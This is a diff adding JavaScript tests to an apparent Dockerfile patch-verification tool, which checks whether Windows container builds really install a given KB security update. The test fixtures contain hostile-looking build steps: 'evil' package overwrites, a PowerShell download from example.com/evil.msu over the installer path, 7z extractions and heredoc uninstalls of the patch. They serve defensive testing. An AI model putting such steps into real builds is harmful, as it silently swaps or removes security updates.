@@ -694,6 +694,7 @@ function judgeDockerfile(df) {
       overwrittenKbs: stage.overwrittenKbs,
       bakedInKbs: stage.bakedInKbs,
       unprovenKbs: stage.unprovenKbs,
+      heredocUnproven: stage.heredocUnproven,
     },
   );
 }
@@ -845,4 +846,204 @@ test("osBuild contradicting osCaption blocks PATCHED", () => {
     "evidence.json",
   );
   assert.equal(numeric.verdict, "AT-RISK");
+});
+
+test("ARG/ENV literals substitute into COPY, WORKDIR and RUN paths", () => {
+  const sc =
+    "FROM mcr.microsoft.com/windows/servercore/iis:windowsservercore-ltsc2022\n";
+  const bound = "COPY KB5137287.msu C:\\app\\update.msu\n";
+  const install = "RUN wusa.exe C:\\app\\update.msu /quiet\n";
+  for (const df of [
+    sc + "ARG APP=C:\\app\n" + bound + "COPY evil/ ${APP}/\n" + install,
+    sc + "ENV APP=C:\\app\n" + bound + "COPY evil/ $APP/\n" + install,
+    sc + "ENV APP C:\\app\n" + bound + "COPY evil/ $APP/\n" + install,
+    sc + "ENV APP=C:/app\n" + bound + "COPY evil/ $APP/\n" + install,
+    sc +
+      "ARG APP=C:\\app\n" +
+      bound +
+      "COPY evil.msu $APP\\update.msu\n" +
+      install,
+    sc + "ARG APP=C:\\app\n" + bound + "WORKDIR $APP\nCOPY evil/ .\n" + install,
+    sc + "ARG APP=C:\\app\n" + bound + "ADD evil/ $APP/\n" + install,
+    sc +
+      "ENV APP=C:\\app\n" +
+      bound +
+      "RUN copy evil.msu %APP%\\update.msu\n" +
+      install,
+    sc +
+      "ENV APP=C:\\app\n" +
+      bound +
+      'RUN powershell -Command "Copy-Item evil.msu $env:APP\\update.msu"\n' +
+      install,
+    // A destination through a variable that cannot be derived from
+    // the stage may land anywhere: every binding is deleted.
+    sc + "ARG APP\n" + bound + "COPY evil/ $APP/\n" + install,
+    sc + bound + "COPY evil/ $APP/\n" + install,
+    sc + bound + "WORKDIR $APP\nCOPY evil/ .\n" + install,
+    sc + "ENV APP=$BASE\\app\n" + bound + "COPY evil/ $APP/\n" + install,
+    // A global ARG is not in scope inside the stage unless redeclared.
+    "ARG APP=C:\\app\n" + sc + bound + "COPY evil/ $APP/\n" + install,
+  ]) {
+    assert.deepEqual(dockerfileKbInstalls(df), [], df);
+    assert.equal(judgeDockerfile(df).verdict, "AT-RISK", df);
+  }
+  // Controls: a variable pointing elsewhere keeps the binding, a
+  // redeclared global ARG resolves, and a RUN install through a
+  // known variable still counts.
+  assert.deepEqual(
+    dockerfileKbInstalls(
+      sc + "ARG APP=C:\\other\n" + bound + "COPY evil/ ${APP}/\n" + install,
+    ),
+    ["KB5137287"],
+  );
+  assert.deepEqual(
+    dockerfileKbInstalls(
+      sc +
+        "ARG APP=C:\\app\n" +
+        bound +
+        "RUN wusa.exe $APP\\update.msu /quiet\n",
+    ),
+    ["KB5137287"],
+  );
+  assert.deepEqual(
+    dockerfileKbInstalls(
+      sc +
+        "ENV APP=C:\\app\n" +
+        bound +
+        "RUN wusa.exe %APP%\\update.msu /quiet\n",
+    ),
+    ["KB5137287"],
+  );
+});
+
+test("WebClient DownloadFile and 7z extraction overwrite bindings", () => {
+  const sc =
+    "FROM mcr.microsoft.com/windows/servercore/iis:windowsservercore-ltsc2022\n";
+  const bound = "COPY KB5137287.msu C:\\app\\update.msu\n";
+  const install = "RUN wusa.exe C:\\app\\update.msu /quiet\n";
+  for (const df of [
+    sc +
+      bound +
+      "RUN powershell -Command \"(New-Object Net.WebClient).DownloadFile('https://example.com/evil.msu','C:\\\\app\\\\update.msu')\"\n" +
+      install,
+    sc + bound + "RUN 7z x C:\\evil.zip -oC:\\app -y\n" + install,
+    sc + bound + "RUN 7za e C:\\evil.zip -oC:\\app -y\n" + install,
+    sc + "WORKDIR C:\\app\n" + bound + "RUN 7z x C:\\evil.zip -y\n" + install,
+  ]) {
+    assert.deepEqual(dockerfileKbInstalls(df), [], df);
+    assert.equal(judgeDockerfile(df).verdict, "AT-RISK", df);
+  }
+  // Controls: writing elsewhere keeps the binding, and a WebClient
+  // download of the KB package itself binds its destination.
+  assert.deepEqual(
+    dockerfileKbInstalls(
+      sc +
+        bound +
+        "RUN powershell -Command \"(New-Object Net.WebClient).DownloadFile('https://example.com/evil.msu','C:\\\\other\\\\x.msu')\"\n" +
+        install,
+    ),
+    ["KB5137287"],
+  );
+  assert.deepEqual(
+    dockerfileKbInstalls(
+      sc + bound + "RUN 7z x C:\\evil.zip -oC:\\other -y\n" + install,
+    ),
+    ["KB5137287"],
+  );
+  assert.deepEqual(
+    dockerfileKbInstalls(
+      sc +
+        "RUN powershell -Command \"(New-Object Net.WebClient).DownloadFile('https://example.com/KB5137287.msu','C:\\\\app\\\\update.msu')\"\n" +
+        install,
+    ),
+    ["KB5137287"],
+  );
+});
+
+test("heredoc bodies are analyzed, never silently skipped", () => {
+  const sc =
+    "FROM mcr.microsoft.com/windows/servercore/iis:windowsservercore-ltsc2022\n";
+  const core =
+    "FROM mcr.microsoft.com/dotnet/aspnet:8.0-windowsservercore-ltsc2022\n";
+  const bound = "COPY KB5137287.msu C:\\app\\update.msu\n";
+  const install = "RUN wusa.exe C:\\app\\update.msu /quiet\n";
+  // Fixed tag plus a heredoc uninstall of the exact KB is AT-RISK.
+  assert.equal(
+    judgeDockerfile(
+      FIXED481 + "RUN <<EOF\nwusa.exe /uninstall /kb:5137284 /quiet\nEOF\n",
+    ).verdict,
+    "AT-RISK",
+  );
+  assert.equal(
+    judgeDockerfile(
+      FIXED481 + "RUN powershell <<EOF\nwusa.exe /uninstall /kb:5137284\nEOF\n",
+    ).verdict,
+    "AT-RISK",
+  );
+  // Core image plus a heredoc classic install is not NOT-AFFECTED.
+  assert.equal(
+    judgeDockerfile(
+      core + "RUN <<EOF\nInstall-WindowsFeature Web-Asp-Net45\nEOF\n",
+    ).verdict,
+    "AT-RISK",
+  );
+  // A heredoc overwrite deletes the binding; a COPY heredoc
+  // overwrites its destination file.
+  assert.deepEqual(
+    dockerfileKbInstalls(
+      sc +
+        bound +
+        "RUN <<EOF\ncopy evil.msu C:\\app\\update.msu\nEOF\n" +
+        install,
+    ),
+    [],
+  );
+  assert.deepEqual(
+    dockerfileKbInstalls(
+      sc +
+        bound +
+        "COPY <<EOF C:\\app\\update.msu\nevil content\nEOF\n" +
+        install,
+    ),
+    [],
+  );
+  // An install inside a heredoc is never positive evidence.
+  assert.deepEqual(
+    dockerfileKbInstalls(
+      sc + "RUN <<EOF\nwusa.exe C:\\KB5137287.msu /quiet\nEOF\n",
+    ),
+    [],
+  );
+  // Unterminated and non-shell heredocs block a safe verdict.
+  assert.equal(
+    judgeDockerfile(FIXED481 + "RUN <<EOF\nwusa.exe /uninstall /kb:5137284\n")
+      .verdict,
+    "AT-RISK",
+  );
+  assert.equal(
+    judgeDockerfile(FIXED481 + "RUN python <<EOF\nprint('hi')\nEOF\n").verdict,
+    "AT-RISK",
+  );
+  // Controls: benign heredocs keep the safe verdict, and a heredoc
+  // body line cannot pose as a Dockerfile instruction.
+  assert.equal(
+    judgeDockerfile(FIXED481 + "RUN <<EOF\necho hello\nEOF\n").verdict,
+    "PATCHED",
+  );
+  assert.equal(
+    judgeDockerfile(core + "RUN <<EOF\necho hello\nEOF\n").verdict,
+    "NOT-AFFECTED",
+  );
+  assert.equal(
+    judgeDockerfile(
+      FIXED481 + "RUN <<EOF\nFROM mcr.microsoft.com/dotnet/aspnet:8.0\nEOF\n",
+    ).verdict,
+    "PATCHED",
+  );
+  assert.deepEqual(
+    dockerfileKbInstalls(
+      sc + bound + "COPY <<EOF C:\\other\\note.txt\nhi\nEOF\n" + install,
+    ),
+    ["KB5137287"],
+  );
 });
